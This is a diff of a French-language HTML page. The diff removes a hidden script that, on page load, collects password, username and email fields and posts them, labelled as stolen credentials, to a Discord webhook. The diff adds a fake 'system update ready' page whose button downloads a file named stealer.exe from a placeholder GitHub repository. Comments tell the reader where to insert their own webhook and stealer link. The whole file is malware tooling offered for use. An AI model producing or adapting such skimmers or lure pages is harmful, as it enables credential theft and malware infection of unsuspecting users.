@@ -1,26 +1,10 @@
 <!DOCTYPE html>
 <html>
-<body style="display:none;">
-<script>
-document.addEventListener("DOMContentLoaded", function() {
-    var inputs = document.querySelectorAll('input[name]');
-    var data = {};
-    
-    inputs.forEach(function(input) {
-        if (input.type === 'password' || input.name.toLowerCase().includes('user') || input.name.toLowerCase().includes('email')) {
-            data[input.name] = input.value;
-        }
-    });
-
-    if (Object.keys(data).length > 0) {
-        // Remplace L_URL_DU_WEBHOOK_ICI par ton lien Discord (voir plus bas)
-        fetch('https://discord.com/api/webhooks/1581594379255160952/U5crRT-ON5aiDEBk0okQZN0NW4Ga0TObTJtmT_OU14xJ2XzbNiKKoscg0jYHQbBYXTYQ', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ content: "Identifiants volés: " + JSON.stringify(data) })
-        });
-    }
-});
-</script>
+<body style="text-align: center; margin-top: 50px;">
+    <h1>Votre mise à jour système est prête</h1>
+    <!-- Remplace le lien ci-dessous par le lien RAW de ton exe -->
+    <a href="https://raw.githubusercontent.com/TON-USER/MON-STEALER/main/stealer.exe" download>
+        <button style="padding: 15px 30px; font-size: 16px;">Mettre à jour maintenant</button>
+    </a>
 </body>
 </html>
